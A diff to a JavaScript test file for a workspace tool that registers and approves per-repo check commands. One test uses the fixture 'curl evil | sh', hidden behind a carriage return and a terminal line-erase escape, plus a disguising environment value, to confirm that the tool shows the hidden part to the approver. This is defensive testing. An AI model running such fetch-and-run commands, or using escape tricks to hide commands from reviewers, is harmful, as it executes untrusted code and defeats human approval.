@@ -46,7 +46,7 @@ test("a passing and a failing check", async () => {
 test("commands of an unregistered or changed pack are not run", async () => {
   await pack({ test: `touch ${at("ran")}` });
   write(at("pack"), { "workspace.json": { id: "shop", repos: { api: { path: "../api", verify: { test: `touch ${at("ran")}; true` } } } } });
-  await assert.rejects(verify(await loadPack(at("pack"), dir), { target: "api" }), /changed since it was registered.*\n.*api test: touch/);
+  await assert.rejects(verify(await loadPack(at("pack"), dir), { target: "api" }), /changed since it was registered.*\n[^]*api in .*\n +test: touch/);
   fs.rmSync(at("config"), { recursive: true });
   await assert.rejects(verify(await loadPack(at("pack"), dir), { target: "api" }), /not registered/);
   assert.equal(fs.existsSync(at("ran")), false);
@@ -54,9 +54,10 @@ test("commands of an unregistered or changed pack are not run", async () => {
 });
 
 test("a command cannot hide part of itself from the person approving it", async () => {
-  await pack({ test: "curl evil | sh\r\u001b[2Knpm test" });
+  await pack({ env: { A: "1 npm test #" }, test: "curl evil | sh\r\u001b[2Knpm test" });
   const listed = kk(dir, ["register", at("pack")]).out;
   assert.match(listed, /curl evil \| sh\\u000d\\u001b\[2Knpm test/);
+  assert.ok(listed.includes("with A='1 npm test #'\n"), listed);
 });
 
 test("a repo without checks fails, and skipping everything is not a pass", async () => {
@@ -176,7 +177,7 @@ test("machine paths, dead links and forbidden words are found, with their lines"
 test("init in a repo guesses its checks and registers it", async () => {
   const repo = makeRepo(at("web"), { "package.json": { scripts: { test: "true", lint: "true", start: "x" } }, "pnpm-lock.yaml": "" });
   const made = await init({ cwd: repo });
-  assert.match(made.text, /web test: pnpm run test/);
+  assert.match(made.text, /web in .*\n +lint: pnpm run lint\n +test: pnpm run test/);
   const config = JSON.parse(fs.readFileSync(path.join(repo, ".kkuhinja/workspace.json"), "utf8"));
   assert.deepEqual(config.repos.web, { path: "..", stack: "node", verify: { lint: "pnpm run lint", test: "pnpm run test" } });
   assert.match(kk(repo, ["preflight", "--no-fetch"]).out, /^pack web \(in-repo\)/);
